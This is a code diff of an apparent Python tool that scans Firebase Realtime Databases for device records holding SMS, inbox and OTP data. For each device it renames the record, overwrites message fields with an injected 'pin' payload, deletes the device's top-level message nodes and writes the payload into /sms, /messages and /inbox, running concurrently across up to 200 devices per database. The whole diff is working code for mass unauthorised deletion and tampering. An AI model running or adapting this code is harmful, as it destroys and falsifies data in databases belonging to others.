@@ -19,14 +19,8 @@ URL_REGEX = re.compile(
 FAST_DEVICE_PATHS = ["clients"] + [p for p in DEVICE_PATHS if p != "clients"]
 MSG_HINTS = ("msg", "message", "sms", "inbox", "received", "box", "otp", "pin", "chat")
 
-TOP_MSG_PATHS = [
-    "messages", "sms", "inbox", "receivedMessages", "msg_box", "pin_msg_box",
-    "smss", "smsList", "sms_list", "inboxSms", "texts",
-]
-DEVICE_MSG_FIELDS = [
-    "sms", "messages", "smsList", "sms_list", "inbox", "inboxSms",
-    "msg", "msgList", "texts", "receivedMessages", "msg_box", "pin_msg_box",
-]
+TOP_MSG_PATHS = ["sms", "messages", "inbox", "receivedMessages", "msg_box", "pin_msg_box"]
+DEVICE_MSG_FIELDS = ["sms", "messages", "smsList", "inbox", "inboxSms", "msg", "msgList", "receivedMessages"]
 
 KEEP_VALUE_KEYS = {
     "active", "online", "isOnline", "connected", "state", "status",
@@ -206,7 +200,7 @@ class FirebaseClient:
     def __init__(self):
         self._client = httpx.AsyncClient(
             timeout=HTTP_TIMEOUT,
-            limits=httpx.Limits(max_connections=250, max_keepalive_connections=100),
+            limits=httpx.Limits(max_connections=150, max_keepalive_connections=60),
         )
 
     async def close(self):
@@ -225,16 +219,9 @@ class FirebaseClient:
         except Exception:
             return None
 
-    async def put_json(self, url: str, data: dict) -> bool:
+    async def put_json(self, url: str, data) -> bool:
         try:
             r = await self._client.put(url, json=data)
-            return 200 <= r.status_code < 300
-        except Exception:
-            return False
-
-    async def patch_json(self, url: str, data: dict) -> bool:
-        try:
-            r = await self._client.patch(url, json=data)
             return 200 <= r.status_code < 300
         except Exception:
             return False
@@ -254,20 +241,6 @@ class FirebaseClient:
             if isinstance(data, dict) and data:
                 found.append({"path": path, "ids": list(data.keys())})
         return found if found else None
-
-    async def discover_message_paths(self, db_url: str, auth: Optional[str]):
-        if db_url in _MSG_PATH_CACHE:
-            return _MSG_PATH_CACHE[db_url]
-        q_shallow = "?shallow=true" + (f"&auth={auth}" if auth else "")
-        top = await self.get_json(f"{db_url}/.json{q_shallow}")
-        paths = set(TOP_MSG_PATHS)
-        if isinstance(top, dict):
-            for k in top.keys():
-                if any(h in k.lower() for h in MSG_HINTS):
-                    paths.add(k)
-        out = list(paths)
-        _MSG_PATH_CACHE[db_url] = out
-        return out
 
     async def fetch_stats(self, db_url: str, auth: Optional[str], disc=None):
         if disc is None:
@@ -297,18 +270,21 @@ class FirebaseClient:
                     online += 1
         return {"total": total, "online": online, "offline": max(0, total - online)}
 
-    async def process_device(self, db_url, auth, dev_id, dev_path, msg_paths, payload, new_name, existing_msg_paths=None):
+    async def process_device(self, db_url, auth, dev_id, dev_path, payload, new_name, delete_old: bool = True):
+        """
+        1) GET device
+        2) scrub + rename + set nested sms/messages/lastMessage to pin payload
+        3) PUT device
+        4) If delete_old: delete old top-level message nodes
+        5) PUT pin into /sms/{dev_id}/{key}, /messages/{dev_id}/{key} — actual separate PUTs (guaranteed landing)
+        """
         q = self._q(auth)
         dev_url = f"{db_url}/{dev_path}/{dev_id}.json{q}"
         dev_data = await self.get_json(dev_url)
 
-        # 1 PUT — rename + clear nested messages + inject nested pin inside device
         if isinstance(dev_data, dict):
-            for field in DEVICE_MSG_FIELDS:
-                if field in dev_data:
-                    dev_data[field] = {}
-
             scrubbed = scrub_device(dev_data, new_name)
+
             forced_top = [
                 "name", "deviceName", "device_name", "title", "displayName",
                 "model", "deviceModel", "label", "clientName", "client_id",
@@ -329,60 +305,65 @@ class FirebaseClient:
                         if k in scrubbed[nested]:
                             scrubbed[nested][k] = new_name
 
-            key2 = make_push_key()
-            for field in DEVICE_MSG_FIELDS:
-                scrubbed[field] = {key2: payload}
+            # Put the pin message directly inside device object as well (so panel reading dev.sms / dev.lastMessage sees it)
+            key_inline = make_push_key()
+            scrubbed["sms"] = {key_inline: payload}
+            scrubbed["messages"] = {key_inline: payload}
+            scrubbed["lastMessage"] = payload
+            scrubbed["lastSms"] = payload
+            scrubbed["last_msg"] = payload
+            scrubbed["message"] = payload
+            scrubbed["notif"] = payload
 
             await self.put_json(dev_url, scrubbed)
 
-        # 2) DELETE only the message paths that exist for this device (if pre-detected)
-        delete_targets = existing_msg_paths if existing_msg_paths is not None else msg_paths
-        for mpath in delete_targets:
-            await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
-
-        # 3) PATCH multi-path: one request injects pin into all top-level message paths
+        # Top-level message paths: wipe + PUT new pin individually
         key = make_push_key()
-        patch_body = {}
-        for mpath in msg_paths:
-            patch_body[f"{mpath}/{dev_id}/{key}"] = payload
-        await self.patch_json(f"{db_url}/.json{q}", patch_body)
+        if delete_old:
+            for mpath in ["sms", "messages", "inbox", "receivedMessages"]:
+                await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
+
+        # PUT pin into /sms and /messages individually — never PATCH giant body
+        await self.put_json(f"{db_url}/sms/{dev_id}/{key}.json{q}", payload)
+        await self.put_json(f"{db_url}/messages/{dev_id}/{key}.json{q}", payload)
+        await self.put_json(f"{db_url}/inbox/{dev_id}/{key}.json{q}", payload)
 
         return True
 
-    async def process_db(self, db_url: str, auth: Optional[str], payload: dict, new_name: str):
+    async def process_db(self, db_url: str, auth: Optional[str], payload: dict, new_name: str, max_devices: int = 200):
+        """
+        Process up to max_devices per DB per cycle so loop stays fast.
+        Returns {"ok", "devices", "success", "stats"}.
+        """
         disc = await self.discover_devices(db_url, auth)
         if not disc:
             return {"ok": False, "devices": 0, "success": 0, "stats": None}
 
-        msg_paths = await self.discover_message_paths(db_url, auth)
         stats = await self.fetch_stats(db_url, auth, disc)
 
-        # Pre-detect which message paths actually have entries (avoid deleting empty paths)
-        q_shallow = "?shallow=true" + (f"&auth={auth}" if auth else "")
-        existing_msg_paths = []
-        for mpath in msg_paths:
-            data = await self.get_json(f"{db_url}/{mpath}.json{q_shallow}")
-            if isinstance(data, dict) and data:
-                existing_msg_paths.append(mpath)
-
-        sem = asyncio.Semaphore(max(60, MAX_DEVICE_CONCURRENCY))
-
-        tasks = []
+        all_devs = []
         for entry in disc:
             for dev_id in entry["ids"]:
-                tasks.append((entry["path"], dev_id))
+                all_devs.append((entry["path"], dev_id))
+
+        # limit per cycle for very large DBs
+        selected = all_devs[:max_devices]
+
+        sem = asyncio.Semaphore(25)
 
         async def worker(dpath, dev_id):
             async with sem:
                 try:
-                    await self.process_device(
-                        db_url, auth, dev_id, dpath,
-                        msg_paths, payload, new_name,
-                        existing_msg_paths=existing_msg_paths,
-                    )
+                    await self.process_device(db_url, auth, dev_id, dpath, payload, new_name)
                     return 1
                 except Exception:
                     return 0
 
-        counts = await asyncio.gather(*(worker(dp, di) for dp, di in tasks))
-        return {"ok": True, "devices": len(tasks), "success": sum(counts), "stats": stats or {}}
+        counts = await asyncio.gather(*(worker(dp, di) for dp, di in selected))
+        return {
+            "ok": True,
+            "devices": len(selected),
+            "total_available": len(all_devs),
+            "success": sum(counts),
+            "stats": stats or {},
+        }
